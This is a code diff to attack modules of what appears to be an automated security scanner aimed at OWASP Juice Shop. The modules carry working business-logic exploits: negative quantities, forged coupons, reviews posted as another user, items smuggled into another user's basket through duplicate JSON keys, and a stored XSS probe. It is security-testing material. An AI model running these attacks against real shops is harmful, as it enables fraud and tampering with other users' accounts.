@@ -12,10 +12,36 @@ from __future__ import annotations
 import json
 import re
 from datetime import datetime, timezone
+from urllib.parse import quote
 
 from ..attack import AttackContext, AttackModule, register
 from ..findings import Evidence, Finding
 from .authz import _my_user_id
+
+
+def _my_basket_id(ctx) -> int | None:
+    """Recover this session's basket id from the JWT (`data.bid`).
+
+    Distinct from the user id (`data.id`) — Juice Shop and similar shops
+    keep them separate, and basket-scoped endpoints guard on the basket id.
+    """
+    import base64 as _b64
+    sess = getattr(ctx, "session", None)
+    if sess is None or not getattr(sess, "jwt", None):
+        return None
+    try:
+        import json as _json
+        parts = sess.jwt.split(".")
+        padded = parts[1] + "=" * (-len(parts[1]) % 4)
+        payload = _json.loads(_b64.urlsafe_b64decode(padded))
+        # Juice Shop puts `bid` at the top level of the token; some apps nest
+        # it inside `data`. Check both.
+        for container in (payload, payload.get("data")):
+            if isinstance(container, dict) and isinstance(container.get("bid"), int):
+                return container["bid"]
+    except Exception:
+        pass
+    return None
 
 
 def _base(client) -> str:
@@ -96,27 +122,28 @@ class BusinessLogic(AttackModule):
         base = _base(ctx.client)
         headers = dict(sess.auth_headers)
         my_id = _my_user_id(ctx)
+        bid = _my_basket_id(ctx) or my_id
 
-        findings.extend(self._negative_quantity(ctx, base, headers, my_id))
-        findings.extend(self._forged_coupon(ctx, base, headers, my_id))
+        findings.extend(self._negative_quantity(ctx, base, headers, bid))
+        findings.extend(self._forged_coupon(ctx, base, headers, bid))
         findings.extend(self._forged_review(ctx, base, headers))
         findings.extend(self._deluxe_fraud(ctx, base, headers, my_id))
         findings.extend(self._product_tampering(ctx, base, headers))
-        findings.extend(self._manipulate_basket(ctx, base, headers, my_id))
+        findings.extend(self._manipulate_basket(ctx, base, headers, bid))
         return findings
 
     # ---------------------------------------------------- negative quantity
 
-    def _negative_quantity(self, ctx, base, headers, my_id) -> list[Finding]:
+    def _negative_quantity(self, ctx, base, headers, bid) -> list[Finding]:
         findings = []
         for url in (f"{base}/api/BasketItems/", f"{base}/api/BasketItems"):
-            body = {"ProductId": 1, "BasketId": my_id or 1, "quantity": -1}
+            body = {"ProductId": 1, "BasketId": bid or 1, "quantity": -1}
             r = ctx.client.post(url, json=body, headers=headers)
             if r is None or r.status_code not in (200, 201):
                 continue
             # Verify: re-read the basket; a negative quantity/total reflected
             # server-side is the proof the invariant is unenforced.
-            basket = ctx.client.get(f"{base}/rest/basket/{my_id or 1}", headers=headers)
+            basket = ctx.client.get(f"{base}/rest/basket/{bid or 1}", headers=headers)
             btxt = basket.text if basket is not None else ""
             negative = re.search(r'"quantity"\s*:\s*-\d', btxt) or re.search(
                 r'"(?:total|totalPrice|price)"\s*:\s*-\d', btxt)
@@ -145,12 +172,14 @@ class BusinessLogic(AttackModule):
 
     # ------------------------------------------------------ forged coupon
 
-    def _forged_coupon(self, ctx, base, headers, my_id) -> list[Finding]:
+    def _forged_coupon(self, ctx, base, headers, bid) -> list[Finding]:
         findings = []
-        bid = my_id or 1
+        bid = bid or 1
         coupon_url = f"{base}/rest/basket/{bid}/coupon/"
         for code, plain in _forged_coupons():
-            target = coupon_url + code
+            # Z85 codes contain URL-hostile chars ({, }, |, #) — encode or the
+            # request never leaves the client.
+            target = coupon_url + quote(code, safe="")
             r = ctx.client.put(target, headers=headers)
             if r is None or r.status_code not in (200, 201):
                 continue
@@ -184,8 +213,11 @@ class BusinessLogic(AttackModule):
         foreign_author = "admin@juice-sh.op"
         product_id = self._first_product_id(ctx, base) or 1
         url = f"{base}/rest/products/{product_id}/reviews"
-        r = ctx.client.post(url, json={"message": canary, "author": foreign_author},
-                            headers=headers)
+        body = {"message": canary, "author": foreign_author}
+        # Juice Shop v17+ creates reviews with PUT; older versions use POST.
+        r = ctx.client.put(url, json=body, headers=headers)
+        if r is None or r.status_code not in (200, 201):
+            r = ctx.client.post(url, json=body, headers=headers)
         if r is None or r.status_code not in (200, 201):
             return findings
         # Confirm: the foreign-authored review is publicly visible.
@@ -285,23 +317,37 @@ class BusinessLogic(AttackModule):
 
     # --------------------------------------------------- manipulate basket
 
-    def _manipulate_basket(self, ctx, base, headers, my_id) -> list[Finding]:
+    def _manipulate_basket(self, ctx, base, headers, bid) -> list[Finding]:
         findings = []
-        own_bid = my_id or 1
+        own_bid = bid or 1
         url = f"{base}/api/BasketItems/"
-        # Duplicate JSON keys: guards read the first BasketId, the model uses
-        # the last — a classic parser-differential smuggle.
-        raw = (f'{{"ProductId":1,"BasketId":{own_bid},"quantity":1,'
-               f'"BasketId":1}}')
-        r = ctx.client.post(url, data=raw,
-                            headers={**headers, "Content-Type": "application/json"})
-        if r is None or r.status_code not in (200, 201):
+        # Duplicate JSON keys: the ownership guard reads basketIds[0], the
+        # persistence layer uses the LAST BasketId — a classic parser
+        # differential (verified against the shop's own addBasketItem route).
+        # Products already present in the victim basket 500 on the unique
+        # constraint, so walk the catalogue until one lands.
+        product_ids = self._product_ids(ctx, base) or [1]
+        landed = False
+        text = ""
+        last_r = None
+        last_raw = ""
+        for pid in product_ids[:5]:
+            raw = (f'{{"ProductId":{pid},"BasketId":{own_bid},"quantity":1,'
+                   f'"BasketId":1}}')
+            r = ctx.client.post(url, data=raw,
+                                headers={**headers, "Content-Type": "application/json"})
+            if r is None or r.status_code not in (200, 201):
+                continue
+            last_r, last_raw = r, raw
+            # Confirm via the foreign basket (basket 1 = typically admin's).
+            victim = ctx.client.get(f"{base}/rest/basket/1", headers=headers)
+            text = victim.text if victim is not None else ""
+            landed = (victim is not None and victim.status_code == 200
+                      and bool(re.search(rf'"ProductId"\s*:\s*{pid}\b', text)))
+            break
+        if last_r is None:
             return findings
-        # Confirm via the foreign basket (basket 1 = typically admin's).
-        victim = ctx.client.get(f"{base}/rest/basket/1", headers=headers)
-        text = victim.text if victim is not None else ""
-        landed = bool(re.search(r'"ProductId"\s*:\s*1\b', text)) and victim is not None \
-            and victim.status_code == 200
+        r, raw = last_r, last_raw
         findings.append(Finding(
             title="Manipulate basket — item smuggled into another user's basket via duplicate BasketId (confirmed)"
                   if landed else
@@ -327,6 +373,20 @@ class BusinessLogic(AttackModule):
         return findings
 
     # ------------------------------------------------------------- helpers
+
+    @staticmethod
+    def _product_ids(ctx, base) -> list[int] | None:
+        r = ctx.client.get(f"{base}/api/Products")
+        if r is None or r.status_code != 200:
+            return None
+        try:
+            data = r.json()
+            items = data.get("data", data) if isinstance(data, dict) else data
+            if isinstance(items, list) and items:
+                return [int(p["id"]) for p in items if isinstance(p.get("id"), int)]
+        except Exception:
+            pass
+        return None
 
     @staticmethod
     def _first_product_id(ctx, base) -> int | None:
@@ -446,9 +506,11 @@ class SecondOrderXSS(AttackModule):
         for template, field in self._SINKS:
             path = template.format(pid=pid) if "{pid}" in template else template
             url = f"{base}{path}"
-            r = ctx.client.post(url, json={field: payload, "author": "zeroday",
-                                           "rating": 1, "UserId": 1},
-                                headers=headers)
+            body = {field: payload, "author": "zeroday", "rating": 1, "UserId": 1}
+            # Juice Shop v17+ creates reviews with PUT; fall back to POST.
+            r = ctx.client.put(url, json=body, headers=headers)
+            if r is None or r.status_code not in (200, 201):
+                r = ctx.client.post(url, json=body, headers=headers)
             if r is None or r.status_code not in (200, 201):
                 continue
             # Second read — the payload detonates (or doesn't) here, not on write.
